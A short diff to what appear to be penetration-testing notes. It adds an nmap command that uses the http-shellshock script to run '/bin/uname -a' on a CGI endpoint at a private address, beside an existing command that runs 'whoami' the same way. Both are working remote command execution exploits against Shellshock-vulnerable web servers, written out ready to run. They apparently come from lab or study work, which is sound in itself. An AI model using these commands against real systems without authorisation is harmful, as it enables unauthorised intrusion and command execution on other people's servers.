@@ -20,3 +20,8 @@ Use Edit view to see intact code
 ## nmap scan involving http-shellshock
 
 sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /usr/bin/whoami" 10.0.5.23
+
+
+## remote execution of uname command
+
+sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/uname -a" 10.0.5.23
